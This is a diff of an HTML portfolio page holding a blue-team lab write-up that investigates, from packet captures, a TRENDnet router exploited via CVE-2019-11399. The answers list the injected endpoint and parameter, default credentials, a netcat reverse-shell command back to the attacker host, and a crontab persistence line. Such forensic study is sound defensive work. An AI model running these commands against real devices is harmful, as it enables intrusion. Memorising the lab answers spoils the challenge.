@@ -1,5 +1,5 @@
 <!DOCTYPE html>
-<html lang="en">
+<html lang="en" class="scroll-smooth">
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
@@ -10,35 +10,73 @@
     <meta name="ctf-difficulty" content="Easy">
     <meta name="ctf-category" content="Security Operations">
     <meta name="ctf-description" content="">
-    <meta name="ctf-tags" content="#Wireshark #LinuxCLITools #Crontab">
-    <meta name="ctf-tools" content="Wireshark, LinuxCLI, Crontab">
+    <meta name="ctf-tags" content="#Wireshark #LinuxCLI">
+    <meta name="ctf-tools" content="Wireshark, LinuxCLI">
+    <meta name="ctf-cardtags" content="Wireshark, LinuxCLI">
     <meta name="ctf-proof" content="https://blueteamlabs.online/achievement/share/172832/254">
-    <meta name="ctf-mitre" content="T1053.003, T1059.004, T1078.001, T1090, T1190">
+    <meta name="ctf-mitre" content="T1053.003, T1059, T1190, T1571">
     <meta name="ctf-date" content="2026-10-13">
-    
+
     <title>Trend</title>
     <script src="https://cdn.tailwindcss.com"></script>
     <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
 </head>
 <body class="bg-slate-950 text-slate-200 font-sans antialiased selection:bg-cyan-500 selection:text-slate-950">
-    <main class="max-w-4xl mx-auto px-4 py-12 sm:px-6 lg:px-8">
-        <a href="../writeups.html" class="inline-flex items-center gap-2 text-slate-400 hover:text-cyan-400 text-sm font-mono mb-8 transition-colors">
-            <i class="fa-solid fa-arrow-left text-xs"></i> Back to Writeup Dashboard
+
+    <!-- Top Mobile/Tablet Bar (hidden on large screens) -->
+    <div class="lg:hidden border-b border-slate-800/80 bg-slate-950/95 sticky top-0 z-40 px-4 py-3 flex items-center justify-between">
+        <a href="../writeups.html" class="inline-flex items-center gap-2 text-slate-400 hover:text-cyan-400 text-xs font-mono">
+            <i class="fa-solid fa-arrow-left"></i> Dashboard
         </a>
-        <article class="prose prose-invert max-w-none space-y-6">
-        
-<div class="max-w-5xl mx-auto px-4 py-8">
+        <span class="font-mono text-xs text-slate-500 truncate max-w-[60%]">Trend</span>
+    </div>
+
+    <div class="max-w-[1400px] mx-auto px-4 py-8 sm:px-6 lg:px-8 grid grid-cols-1 lg:grid-cols-[240px_minmax(0,1fr)_240px] gap-8 items-start">
+
+        <!-- LEFT STICKY SIDEBAR: Profile & Navigation -->
+        <aside class="hidden lg:flex flex-col gap-5 sticky top-8">
+            <div class="bg-[#0B1120] border border-slate-800/80 rounded-2xl p-5 text-center shadow-xl">
+                <img src="../Assets/IMG/Mug_enhanced_smol.jpeg" alt="Oliver Hersee"
+                     class="w-24 h-24 rounded-full mx-auto object-cover border-2 border-cyan-800/70 mb-3 shadow-md"
+                     onerror="this.style.display='none'">
+                <h2 class="text-base font-bold text-slate-100">Oliver Hersee</h2>
+                <p class="font-mono text-xs text-cyan-400">SOC Analyst &amp; DFIR</p>
+            </div>
+
+            <nav class="bg-[#0B1120] border border-slate-800/80 rounded-2xl p-3 space-y-1 font-mono text-xs shadow-xl">
+                <a href="../writeups.html" class="flex items-center gap-2.5 px-3 py-2 rounded-lg text-slate-300 hover:text-cyan-400 hover:bg-slate-800/60 transition-colors">
+                    <i class="fa-solid fa-arrow-left w-4 text-center"></i> Writeup Dashboard
+                </a>
+                <a href="../index.html" class="flex items-center gap-2.5 px-3 py-2 rounded-lg text-slate-300 hover:text-cyan-400 hover:bg-slate-800/60 transition-colors">
+                    <i class="fa-solid fa-house w-4 text-center"></i> Portfolio Home
+                </a>
+                <a href="../index.html#certifications" class="flex items-center gap-2.5 px-3 py-2 rounded-lg text-slate-300 hover:text-cyan-400 hover:bg-slate-800/60 transition-colors">
+                    <i class="fa-solid fa-certificate w-4 text-center"></i> Certifications
+                </a>
+                <hr class="border-slate-800/80 my-2">
+                <a href="https://www.linkedin.com/" target="_blank" rel="noopener noreferrer" class="flex items-center gap-2.5 px-3 py-2 rounded-lg text-slate-400 hover:text-cyan-400 hover:bg-slate-800/60 transition-colors">
+                    <i class="fa-brands fa-linkedin w-4 text-center"></i> LinkedIn
+                </a>
+                <a href="https://blueteamlabs.online/" target="_blank" rel="noopener noreferrer" class="flex items-center gap-2.5 px-3 py-2 rounded-lg text-slate-400 hover:text-cyan-400 hover:bg-slate-800/60 transition-colors">
+                    <i class="fa-solid fa-shield-halved w-4 text-center"></i> Blue Team Labs Online
+                </a>
+                <button type="button" onclick="window.scrollTo({top: 0, behavior: 'smooth'})" class="w-full flex items-center gap-2.5 px-3 py-2 rounded-lg text-slate-500 hover:text-slate-200 hover:bg-slate-800/60 transition-colors">
+                    <i class="fa-solid fa-arrow-up w-4 text-center"></i> Back to Top
+                </button>
+            </nav>
+        </aside>
+
+        <!-- CENTER COLUMN: Main Writeup Content -->
+        <main class="min-w-0">
+            <article class="prose prose-invert max-w-none space-y-6">
+                
 <p class="font-mono text-xs text-slate-500 uppercase tracking-widest mb-2">// BLUE TEAM LABS ONLINE · WRITEUP</p>
 <h1 class="text-4xl sm:text-5xl font-bold text-slate-100 tracking-tight mb-4">Trend</h1>
 <div class="flex flex-wrap gap-2 mb-6 font-mono text-xs font-semibold uppercase">
-<span class="bg-cyan-950/80 text-cyan-400 border border-cyan-800/80 px-3 py-1 rounded">BLUE TEAM LABS ONLINE</span>
+<span class="bg-cyan-950/80 text-cyan-400 border border-cyan-800/80 px-3 py-1 rounded">Blue Team Labs Online</span>
 <span class="bg-slate-900 text-slate-400 border border-slate-800 px-3 py-1 rounded">Easy</span>
-<span class="bg-slate-900 text-slate-400 border border-slate-800 px-3 py-1 rounded">INCIDENT RESPONSE</span>
-<span class="bg-slate-900/80 text-cyan-300 border border-cyan-900/60 px-3 py-1 rounded">#PCAP</span>
-<span class="bg-slate-900/80 text-cyan-300 border border-cyan-900/60 px-3 py-1 rounded">#NetworkForensics</span>
-<span class="bg-slate-900/80 text-cyan-300 border border-cyan-900/60 px-3 py-1 rounded">#Router</span>
-<span class="bg-slate-900/80 text-cyan-300 border border-cyan-900/60 px-3 py-1 rounded">#Exploitation</span>
-<span class="bg-slate-900/80 text-cyan-300 border border-cyan-900/60 px-3 py-1 rounded">#ReverseShell</span>
+<span class="bg-slate-900 text-slate-400 border border-slate-800 px-3 py-1 rounded">Security Operations</span>
+<span class="bg-slate-900/80 text-cyan-300 border border-cyan-900/60 px-3 py-1 rounded">#Wireshark</span><span class="bg-slate-900/80 text-cyan-300 border border-cyan-900/60 px-3 py-1 rounded">#LinuxCLI</span>
 </div>
 <div class="flex flex-wrap items-center gap-3 my-6 font-mono text-xs">
 <a class="inline-flex items-center gap-2 bg-[#092b38] border border-cyan-800 text-cyan-400 hover:bg-cyan-900/50 px-4 py-2 rounded-lg transition-all" href="../writeups.html"><i class="fa-solid fa-arrow-left text-xs"></i> Back to Writeup Dashboard</a>
@@ -46,124 +84,243 @@
 </div>
 <h2 class="text-2xl font-bold text-slate-100 mb-4 font-sans">Executive Summary &amp; Overview</h2>
 <p class="text-slate-300 text-sm sm:text-base leading-relaxed space-y-4 mb-8 font-sans">
-This incident investigation centers around the compromise of an unpatched router exposed to the internal network. An attacker operating from workstation <code class="font-mono text-cyan-400">192.168.10.2</code> systematically probed, exploited, and established persistent command-and-control access over the target device (<code class="font-mono text-cyan-400">192.168.10.1</code>). By examining packet captures (<code class="font-mono text-cyan-400">PCAP</code>) and HTTP traffic, analysts can trace how a known firmware vulnerability (<code class="font-mono text-cyan-400">CVE-2019-11399</code>) was leveraged to inject shell commands into parameter fields, leading to an interactive reverse shell session and crontab-based persistence.
-</p>
+    This investigation centers on a network compromise involving an edge networking device—specifically a <code class="font-mono text-cyan-400 bg-cyan-950/40 px-1.5 py-0.5 rounded text-xs">TRENDnet TEW-652BRU</code> router at <code class="font-mono text-cyan-400 bg-cyan-950/40 px-1.5 py-0.5 rounded text-xs">192.168.10.1</code>. The analysis of captured network traffic (<code class="font-mono text-cyan-400 bg-cyan-950/40 px-1.5 py-0.5 rounded text-xs">PCAP</code>) reveals that an internal threat actor operating from <code class="font-mono text-cyan-400 bg-cyan-950/40 px-1.5 py-0.5 rounded text-xs">192.168.10.2</code> leveraged HTTP POST requests to exploit an unauthenticated firmware command injection vulnerability (<code class="font-mono text-cyan-400 bg-cyan-950/40 px-1.5 py-0.5 rounded text-xs">CVE-2019-11399</code>). Following initial execution, the attacker stabilized their access via an interactive reverse shell over port <code class="font-mono text-cyan-400 bg-cyan-950/40 px-1.5 py-0.5 rounded text-xs">4444</code> and established persistence through cron job modification.
+  </p>
 <h2 class="text-2xl font-bold text-slate-100 mb-4 font-sans">Execution Chain &amp; MITRE ATT&amp;CK Mapping</h2>
 <div class="bg-[#0B1120] border border-slate-800/80 rounded-xl p-6 mb-6 shadow-xl space-y-4">
-<p class="text-slate-300 text-sm font-sans leading-relaxed">
-<strong class="text-cyan-400 font-mono text-xs font-semibold">Stage 1 — Reconnaissance &amp; Initial Access:</strong> The attacker scans the network, identifies the vulnerable Trendnet router at <code class="font-mono text-cyan-400">192.168.10.1</code>, and utilizes default administrator credentials (<code class="font-mono text-cyan-400">admin:admin</code>) discovered via HTTP Post forms.
-</p>
-<p class="text-slate-300 text-sm font-sans leading-relaxed">
-<strong class="text-cyan-400 font-mono text-xs font-semibold">Stage 2 — Exploitation:</strong> Leveraging <code class="font-mono text-cyan-400">CVE-2019-11399</code>, the attacker targets the <code class="font-mono text-cyan-400">/get_set.ccp</code> endpoint, manipulating the <code class="font-mono text-cyan-400">lanHostCfg_HostName_1.1.1.0.0</code> parameter to inject arbitrary shell commands.
-</p>
-<p class="text-slate-300 text-sm font-sans leading-relaxed">
-<strong class="text-cyan-400 font-mono text-xs font-semibold">Stage 3 — Command Execution &amp; Reverse Shell:</strong> Initial test commands are executed, followed by establishing an outbound interactive reverse shell connection back to the attacker's machine over port <code class="font-mono text-cyan-400">4444</code>.
-</p>
-<p class="text-slate-300 text-sm font-sans leading-relaxed">
-<strong class="text-cyan-400 font-mono text-xs font-semibold">Stage 4 — Persistence:</strong> The attacker modifies the system crontab file to ensure the reverse shell script executes automatically upon reboot (<code class="font-mono text-cyan-400">@reboot /tmp/shell.sh</code>).
-</p>
+<p class="text-slate-300 text-sm font-sans leading-relaxed"><strong class="text-cyan-400 font-mono text-xs font-semibold">Stage 1 — Initial Reconnaissance &amp; Access:</strong> The attacker identified the vulnerable TRENDnet router model (<code class="font-mono text-cyan-400 bg-cyan-950/40 px-1.5 py-0.5 rounded text-xs">TEW-652BRU_1.00b12</code>) at <code class="font-mono text-cyan-400 bg-cyan-950/40 px-1.5 py-0.5 rounded text-xs">192.168.10.1</code> and authenticated via HTTP POST forms.</p>
+<p class="text-slate-300 text-sm font-sans leading-relaxed"><strong class="text-cyan-400 font-mono text-xs font-semibold">Stage 2 — Exploitation:</strong> Exploiting <code class="font-mono text-cyan-400 bg-cyan-950/40 px-1.5 py-0.5 rounded text-xs">CVE-2019-11399</code> by manipulating the <code class="font-mono text-cyan-400 bg-cyan-950/40 px-1.5 py-0.5 rounded text-xs">lanHostCfg_HostName_1.1.1.0.0</code> parameter on <code class="font-mono text-cyan-400 bg-cyan-950/40 px-1.5 py-0.5 rounded text-xs">/get_set.ccp</code>, executing initial test commands.</p>
+<p class="text-slate-300 text-sm font-sans leading-relaxed"><strong class="text-cyan-400 font-mono text-xs font-semibold">Stage 3 — Command &amp; Control:</strong> Establishing an interactive reverse shell using netcat back to the attacker machine (<code class="font-mono text-cyan-400 bg-cyan-950/40 px-1.5 py-0.5 rounded text-xs">192.168.10.2</code>) over port <code class="font-mono text-cyan-400 bg-cyan-950/40 px-1.5 py-0.5 rounded text-xs">4444</code>.</p>
+<p class="text-slate-300 text-sm font-sans leading-relaxed"><strong class="text-cyan-400 font-mono text-xs font-semibold">Stage 4 — Persistence:</strong> Appending a scheduled task entry to <code class="font-mono text-cyan-400 bg-cyan-950/40 px-1.5 py-0.5 rounded text-xs">/etc/crontab</code> to execute <code class="font-mono text-cyan-400 bg-cyan-950/40 px-1.5 py-0.5 rounded text-xs">/tmp/shell.sh</code> on system reboot.</p>
 </div>
 <div class="overflow-x-auto my-6 rounded-xl border border-slate-800/80 bg-[#0B1120] shadow-xl">
 <table class="w-full text-left border-collapse text-xs font-mono">
-<thead class="border-b border-slate-800 bg-slate-900/60 text-slate-400 uppercase tracking-wider">
-<tr><th class="py-3 px-4">STAGE</th><th class="py-3 px-4">TECHNIQUE / SUB-TECHNIQUE</th><th class="py-3 px-4">MITRE ID</th><th class="py-3 px-4">OBSERVED EVIDENCE / IOCs</th></tr>
+<thead>
+<tr class="border-b border-slate-800 bg-slate-900/60 text-slate-400 uppercase tracking-wider">
+<th class="py-3 px-4">STAGE</th>
+<th class="py-3 px-4">TECHNIQUE / SUB-TECHNIQUE</th>
+<th class="py-3 px-4">MITRE ID</th>
+<th class="py-3 px-4">OBSERVED EVIDENCE / IOCs</th>
+</tr>
 </thead>
 <tbody>
-<tr class="border-b border-slate-800/50 hover:bg-slate-800/30 transition-colors"><td class="py-3 px-4 text-cyan-400 font-semibold font-sans">Initial Access</td><td class="py-3 px-4 text-slate-200 font-sans">Valid Accounts</td><td class="py-3 px-4 text-cyan-400 font-semibold whitespace-nowrap">T1078.001</td><td class="py-3 px-4 text-slate-300 font-sans break-words">Default credentials (<code class="font-mono text-cyan-400">admin:admin</code>) found in HTTP Post forms.</td></tr>
-<tr class="border-b border-slate-800/50 hover:bg-slate-800/30 transition-colors"><td class="py-3 px-4 text-cyan-400 font-semibold font-sans">Exploitation</td><td class="py-3 px-4 text-slate-200 font-sans">Exploitation for Client-Side Execution / Web App</td><td class="py-3 px-4 text-cyan-400 font-semibold whitespace-nowrap">T1190</td><td class="py-3 px-4 text-slate-300 font-sans break-words"><code class="font-mono text-cyan-400">CVE-2019-11399</code> targeted via <code class="font-mono text-cyan-400">/get_set.ccp</code> endpoint.</td></tr>
-<tr class="border-b border-slate-800/50 hover:bg-slate-800/30 transition-colors"><td class="py-3 px-4 text-cyan-400 font-semibold font-sans">Execution</td><td class="py-3 px-4 text-slate-200 font-sans">Command and Scripting Interpreter: Unix Shell</td><td class="py-3 px-4 text-cyan-400 font-semibold whitespace-nowrap">T1059.004</td><td class="py-3 px-4 text-slate-300 font-sans break-words">Execution of <code class="font-mono text-cyan-400">mkdir test</code> and interactive shell commands (<code class="font-mono text-cyan-400">whoami</code>).</td></tr>
-<tr class="border-b border-slate-800/50 hover:bg-slate-800/30 transition-colors"><td class="py-3 px-4 text-cyan-400 font-semibold font-sans">Persistence</td><td class="py-3 px-4 text-slate-200 font-sans">Scheduled Task/Job: Cron</td><td class="py-3 px-4 text-cyan-400 font-semibold whitespace-nowrap">T1053.003</td><td class="py-3 px-4 text-slate-300 font-sans break-words">Appending shell execution to <code class="font-mono text-cyan-400">/etc/crontab</code> for reboot persistence.</td></tr>
-<tr class="border-b border-slate-800/50 hover:bg-slate-800/30 transition-colors"><td class="py-3 px-4 text-cyan-400 font-semibold font-sans">Command &amp; Control</td><td class="py-3 px-4 text-slate-200 font-sans">Protocol Tunneling / Proxy</td><td class="py-3 px-4 text-cyan-400 font-semibold whitespace-nowrap">T1090</td><td class="py-3 px-4 text-slate-300 font-sans break-words">Reverse shell communication established over port <code class="font-mono text-cyan-400">4444</code>.</td></tr>
+<tr class="border-b border-slate-800/50 hover:bg-slate-800/30 transition-colors">
+<td class="py-3 px-4 text-cyan-400 font-semibold font-sans">Initial Access</td>
+<td class="py-3 px-4 text-slate-200 font-sans">Exploitation of Public-Facing Application</td>
+<td class="py-3 px-4 text-cyan-400 font-semibold whitespace-nowrap">T1190</td>
+<td class="py-3 px-4 text-slate-300 font-sans break-words">CVE-2019-11399 via /get_set.ccp</td>
+</tr>
+<tr class="border-b border-slate-800/50 hover:bg-slate-800/30 transition-colors">
+<td class="py-3 px-4 text-cyan-400 font-semibold font-sans">Execution</td>
+<td class="py-3 px-4 text-slate-200 font-sans">Command and Scripting Interpreter</td>
+<td class="py-3 px-4 text-cyan-400 font-semibold whitespace-nowrap">T1059</td>
+<td class="py-3 px-4 text-slate-300 font-sans break-words">Shell command injection in hostname parameter</td>
+</tr>
+<tr class="border-b border-slate-800/50 hover:bg-slate-800/30 transition-colors">
+<td class="py-3 px-4 text-cyan-400 font-semibold font-sans">Persistence</td>
+<td class="py-3 px-4 text-slate-200 font-sans">Scheduled Task/Job: Cron</td>
+<td class="py-3 px-4 text-cyan-400 font-semibold whitespace-nowrap">T1053.003</td>
+<td class="py-3 px-4 text-slate-300 font-sans break-words">echo "@reboot /tmp/shell.sh" &gt;&gt; /etc/crontab</td>
+</tr>
+<tr class="border-b border-slate-800/50 hover:bg-slate-800/30 transition-colors">
+<td class="py-3 px-4 text-cyan-400 font-semibold font-sans">Command &amp; Control</td>
+<td class="py-3 px-4 text-slate-200 font-sans">Application Layer Protocol / Port Tunneling</td>
+<td class="py-3 px-4 text-cyan-400 font-semibold whitespace-nowrap">T1571</td>
+<td class="py-3 px-4 text-slate-300 font-sans break-words">Reverse shell via netcat over TCP port 4444</td>
+</tr>
 </tbody>
 </table>
 </div>
 <h2 class="text-2xl font-bold text-slate-100 mb-4 font-sans">Asset Information</h2>
 <div class="overflow-x-auto my-6 rounded-xl border border-slate-800/80 bg-[#0B1120] shadow-xl">
 <table class="w-full text-left border-collapse text-xs font-mono">
-<thead class="border-b border-slate-800 bg-slate-900/60 text-slate-400 uppercase tracking-wider">
-<tr><th class="py-3 px-4">HOSTNAME</th><th class="py-3 px-4">SUMMARY</th></tr>
+<thead>
+<tr class="border-b border-slate-800 bg-slate-900/60 text-slate-400 uppercase tracking-wider">
+<th class="py-3 px-4">HOSTNAME</th>
+<th class="py-3 px-4">SUMMARY</th>
+</tr>
 </thead>
 <tbody>
-<tr class="border-b border-slate-800/50 hover:bg-slate-800/30 transition-colors"><td class="py-3 px-4 text-cyan-400 font-semibold break-all">Router (192.168.10.1)</td><td class="py-3 px-4 text-slate-300 break-words font-sans">Trendnet TEW-652BRU (v1.00b12). IPv4: <code class="font-mono text-cyan-400">192.168.10.1</code>, IPv6: <code class="font-mono text-cyan-400">fe80::605f:b0ff:feaa:3638</code>, MAC: <code class="font-mono text-cyan-400">62:5f:b0:aa:36:38</code>.</td></tr>
-<tr class="border-b border-slate-800/50 hover:bg-slate-800/30 transition-colors"><td class="py-3 px-4 text-cyan-400 font-semibold break-all">Attacker Workstation (192.168.10.2)</td><td class="py-3 px-4 text-slate-300 break-words font-sans">Internal testing machine used to probe, exploit, and host the reverse shell listener on port <code class="font-mono text-cyan-400">4444</code>.</td></tr>
+<tr class="border-b border-slate-800/50 hover:bg-slate-800/30 transition-colors">
+<td class="py-3 px-4 text-cyan-400 font-semibold break-all">192.168.10.1</td>
+<td class="py-3 px-4 text-slate-300 break-words font-sans">TRENDnet TEW-652BRU Router (IPv6: fe80::605f:b0ff:feaa:3638, MAC: 62:5f:b0:aa:36:38)</td>
+</tr>
+<tr class="border-b border-slate-800/50 hover:bg-slate-800/30 transition-colors">
+<td class="py-3 px-4 text-cyan-400 font-semibold break-all">192.168.10.2</td>
+<td class="py-3 px-4 text-slate-300 break-words font-sans">Attacker / Client machine executing the firmware exploit</td>
+</tr>
 </tbody>
 </table>
 </div>
 <h2 class="text-2xl font-bold text-slate-100 mb-6 font-sans">Question &amp; Answer Solutions</h2>
-<p class="text-slate-300 text-sm sm:text-base font-sans mb-6">Let's walk through each investigation question in order, tracing how each artifact and network clue points to the answer.</p>
+<p class="text-slate-300 text-sm sm:text-base font-sans mb-6">Let's walk through each investigation question in order, tracing how each artifact and memory or log clue points to the answer.</p>
 <div class="bg-[#0B1120] border border-slate-800/80 rounded-xl p-6 mb-4 shadow-xl space-y-3">
 <p class="text-slate-200 text-sm font-sans font-medium">1. As the SOC analyst investigating the alert, your first step is to examine the network environment. What is the IP address of the router where the alert originated? (Format: XXX.XXX.XX.X)</p>
 <p class="text-cyan-400 font-mono text-base font-bold tracking-wide break-all">192.168.10.1</p>
-<p class="text-slate-400 text-xs font-sans">Reasoning: Identified by cross-referencing IPv6 addresses from Router Solicitation packets with corresponding ARP traffic.</p>
+<div class="bg-emerald-950/20 border border-emerald-900/40 rounded-lg p-3 text-xs text-slate-300 font-sans"><strong class="text-emerald-400 font-mono uppercase">What Worked:</strong> Cross-referenced IPv6 address information from Router Solicitation packets with ARP packets in the network capture.</div>
 </div>
 <div class="bg-[#0B1120] border border-slate-800/80 rounded-xl p-6 mb-4 shadow-xl space-y-3">
 <p class="text-slate-200 text-sm font-sans font-medium">2. After identifying the router, we need to document its details for the baseline report and check if it’s not patched. What is the router's model number and version? (Format: Model_Version)</p>
 <p class="text-cyan-400 font-mono text-base font-bold tracking-wide break-all">TEW-652BRU_1.00b12</p>
-<p class="text-slate-400 text-xs font-sans">Reasoning: Device identification confirmed the target as a Trendnet router model TEW-652BRU running firmware version 1.00b12.</p>
+<div class="bg-emerald-950/20 border border-emerald-900/40 rounded-lg p-3 text-xs text-slate-300 font-sans"><strong class="text-emerald-400 font-mono uppercase">What Worked:</strong> Inspected device identification headers and traffic fingerprints indicating a TRENDnet device model.</div>
 </div>
 <div class="bg-[#0B1120] border border-slate-800/80 rounded-xl p-6 mb-4 shadow-xl space-y-3">
 <p class="text-slate-200 text-sm font-sans font-medium">3. The logs suggest unauthorized access to the router. Can you identify the username and password the attacker used to gain access? (Format: username:password)</p>
 <p class="text-cyan-400 font-mono text-base font-bold tracking-wide break-all">admin:admin</p>
-<p class="text-slate-400 text-xs font-sans">Reasoning: Default administrative credentials extracted directly from captured HTTP POST authentication form data.</p>
+<div class="bg-emerald-950/20 border border-emerald-900/40 rounded-lg p-3 text-xs text-slate-300 font-sans"><strong class="text-emerald-400 font-mono uppercase">What Worked:</strong> Found authentication tokens and credential submissions inside HTTP POST form data.</div>
 </div>
 <div class="bg-[#0B1120] border border-slate-800/80 rounded-xl p-6 mb-4 shadow-xl space-y-3">
 <p class="text-slate-200 text-sm font-sans font-medium">4. By reviewing the internal network activity, determine the IP address of the machine the attacker used to exploit the router’s firmware. (Format: XXX.XXX.XX.X)</p>
 <p class="text-cyan-400 font-mono text-base font-bold tracking-wide break-all">192.168.10.2</p>
-<p class="text-slate-400 text-xs font-sans">Reasoning: Determined by tracing TCP conversations and identifying the source of malicious HTTP requests.</p>
+<div class="bg-emerald-950/20 border border-emerald-900/40 rounded-lg p-3 text-xs text-slate-300 font-sans"><strong class="text-emerald-400 font-mono uppercase">What Worked:</strong> Determined source IP addresses participating in conversation streams targeting the router interface.</div>
 </div>
 <div class="bg-[#0B1120] border border-slate-800/80 rounded-xl p-6 mb-4 shadow-xl space-y-3">
 <p class="text-slate-200 text-sm font-sans font-medium">5. During the analysis, you pinpoint the vulnerable endpoint used in the attack. What is the full URL of the compromised endpoint? (Format: URL)</p>
 <p class="text-cyan-400 font-mono text-base font-bold tracking-wide break-all">http://192.168.10.1/get_set.ccp</p>
-<p class="text-slate-400 text-xs font-sans">Reasoning: POST requests targeting <code class="font-mono text-cyan-400">/get_set.ccp</code> served as the vector for command injection.</p>
+<div class="bg-emerald-950/20 border border-emerald-900/40 rounded-lg p-3 text-xs text-slate-300 font-sans"><strong class="text-emerald-400 font-mono uppercase">What Worked:</strong> Tracked HTTP request uniform resource locators interacting with router administration scripts.</div>
 </div>
 <div class="bg-[#0B1120] border border-slate-800/80 rounded-xl p-6 mb-4 shadow-xl space-y-3">
 <p class="text-slate-200 text-sm font-sans font-medium">6. While analyzing the attacker’s payloads, which parameter was manipulated to exploit the system? (Format: Parameter)</p>
 <p class="text-cyan-400 font-mono text-base font-bold tracking-wide break-all">lanHostCfg_HostName_1.1.1.0.0</p>
-<p class="text-slate-400 text-xs font-sans">Reasoning: Malicious shell commands were injected directly into the hostname configuration parameter.</p>
+<div class="bg-emerald-950/20 border border-emerald-900/40 rounded-lg p-3 text-xs text-slate-300 font-sans"><strong class="text-emerald-400 font-mono uppercase">What Worked:</strong> Inspected HTTP form parameter bodies where a command shell payload was injected.</div>
 </div>
 <div class="bg-[#0B1120] border border-slate-800/80 rounded-xl p-6 mb-4 shadow-xl space-y-3">
 <p class="text-slate-200 text-sm font-sans font-medium">7. Correlating with the CVE database, identify the specific CVE the attacker used in this incident. (Format: CVE-XXXX-XXXXX)</p>
 <p class="text-cyan-400 font-mono text-base font-bold tracking-wide break-all">CVE-2019-11399</p>
-<p class="text-slate-400 text-xs font-sans">Reasoning: Matched the parameter manipulation and endpoint vulnerability signature against known Trendnet remote command execution CVEs.</p>
+<div class="bg-emerald-950/20 border border-emerald-900/40 rounded-lg p-3 text-xs text-slate-300 font-sans"><strong class="text-emerald-400 font-mono uppercase">What Worked:</strong> Correlated vulnerable endpoint characteristics (<code class="font-mono text-cyan-400 bg-cyan-950/40 px-1.5 py-0.5 rounded text-xs">get_set.ccp</code>) with known vendor firmware advisories.</div>
 </div>
 <div class="bg-[#0B1120] border border-slate-800/80 rounded-xl p-6 mb-4 shadow-xl space-y-3">
 <p class="text-slate-200 text-sm font-sans font-medium">8. In the exploitation phase, the attacker executed their first command on the router firmware. What was this command? (Format: Command)</p>
 <p class="text-cyan-400 font-mono text-base font-bold tracking-wide break-all">mkdir test</p>
-<p class="text-slate-400 text-xs font-sans">Reasoning: Identified by searching PCAP streams for occurrences of shell scripts and examining initial test command execution.</p>
+<div class="bg-emerald-950/20 border border-emerald-900/40 rounded-lg p-3 text-xs text-slate-300 font-sans"><strong class="text-emerald-400 font-mono uppercase">What Worked:</strong> Searched for occurrences of <code class="font-mono text-cyan-400 bg-cyan-950/40 px-1.5 py-0.5 rounded text-xs">shell.sh</code> in the PCAP and followed the TCP stream.</div>
 </div>
 <div class="bg-[#0B1120] border border-slate-800/80 rounded-xl p-6 mb-4 shadow-xl space-y-3">
 <p class="text-slate-200 text-sm font-sans font-medium">9. To build an accurate timeline of events, identify the exact timestamp when the CVE was first exploited. (Format: YYYY-MM-DD HH:MM:SS)</p>
 <p class="text-cyan-400 font-mono text-base font-bold tracking-wide break-all">2025-01-22 14:37:59</p>
-<p class="text-slate-400 text-xs font-sans">Reasoning: The exact timestamp of the very first malicious POST request sent to the vulnerability endpoint.</p>
+<div class="bg-emerald-950/20 border border-emerald-900/40 rounded-lg p-3 text-xs text-slate-300 font-sans"><strong class="text-emerald-400 font-mono uppercase">What Worked:</strong> Identified the timestamp of the very first POST request directed to the vulnerable endpoint.</div>
 </div>
 <div class="bg-[#0B1120] border border-slate-800/80 rounded-xl p-6 mb-4 shadow-xl space-y-3">
 <p class="text-slate-200 text-sm font-sans font-medium">10. The attacker made several unsuccessful attempts to establish a reverse shell. Finally, they succeeded. What command did they use to successfully establish the reverse shell? (Format: Command)</p>
 <p class="text-cyan-400 font-mono text-base font-bold tracking-wide break-all">~/firmadyne/busybox nc 192.168.10.2 4444 -e /bin/sh</p>
-<p class="text-slate-400 text-xs font-sans">Reasoning: Extracted from the TCP stream showing successful execution of netcat pointing to the attacker's listener.</p>
+<div class="bg-emerald-950/20 border border-emerald-900/40 rounded-lg p-3 text-xs text-slate-300 font-sans"><strong class="text-emerald-400 font-mono uppercase">What Worked:</strong> Analyzed sequential payload attempts within HTTP POST streams until a functional netcat invocation was spotted.</div>
 </div>
 <div class="bg-[#0B1120] border border-slate-800/80 rounded-xl p-6 mb-4 shadow-xl space-y-3">
 <p class="text-slate-200 text-sm font-sans font-medium">11. Using the PCAP file, determine the exact timestamp when the attacker successfully established communication with the reverse shell. (Format: YYYY-MM-DD HH:MM:SS)</p>
 <p class="text-cyan-400 font-mono text-base font-bold tracking-wide break-all">2025-01-22 14:42:25</p>
-<p class="text-slate-400 text-xs font-sans">Reasoning: Packet timing analysis confirming active TCP socket connection establishment on port <code class="font-mono text-cyan-400">4444</code>.</p>
+<div class="bg-emerald-950/20 border border-emerald-900/40 rounded-lg p-3 text-xs text-slate-300 font-sans"><strong class="text-emerald-400 font-mono uppercase">What Worked:</strong> Located packet timestamps corresponding to successful TCP handshake establishment on port <code class="font-mono text-cyan-400 bg-cyan-950/40 px-1.5 py-0.5 rounded text-xs">4444</code>.</div>
 </div>
 <div class="bg-[#0B1120] border border-slate-800/80 rounded-xl p-6 mb-4 shadow-xl space-y-3">
 <p class="text-slate-200 text-sm font-sans font-medium">12. After establishing the reverse shell, the attacker issued a command to assess their access level. What was the first command executed? (Format: Command)</p>
 <p class="text-cyan-400 font-mono text-base font-bold tracking-wide break-all">whoami</p>
-<p class="text-slate-400 text-xs font-sans">Reasoning: Standard privilege verification command observed immediately following shell connection.</p>
+<div class="bg-emerald-950/20 border border-emerald-900/40 rounded-lg p-3 text-xs text-slate-300 font-sans"><strong class="text-emerald-400 font-mono uppercase">What Worked:</strong> Followed the interactive TCP stream to observe post-exploitation privilege verification commands.</div>
 </div>
 <div class="bg-[#0B1120] border border-slate-800/80 rounded-xl p-6 mb-4 shadow-xl space-y-3">
 <p class="text-slate-200 text-sm font-sans font-medium">13. The attacker implemented a persistence technique to maintain access. What command did they use to achieve this? (Format: Command)</p>
 <p class="text-cyan-400 font-mono text-base font-bold tracking-wide break-all">echo "@reboot /tmp/shell.sh" &gt;&gt; /etc/crontab</p>
-<p class="text-slate-400 text-xs font-sans">Reasoning: Discovered by inspecting port <code class="font-mono text-cyan-400">4444</code> TCP streams where the attacker appended execution commands to <code class="font-mono text-cyan-400">/etc/crontab</code>.</p>
+<div class="bg-emerald-950/20 border border-emerald-900/40 rounded-lg p-3 text-xs text-slate-300 font-sans"><strong class="text-emerald-400 font-mono uppercase">What Worked:</strong> Inspected the port <code class="font-mono text-cyan-400 bg-cyan-950/40 px-1.5 py-0.5 rounded text-xs">4444</code> TCP stream to uncover persistence setup commands modifying system crontab entries.</div>
 </div>
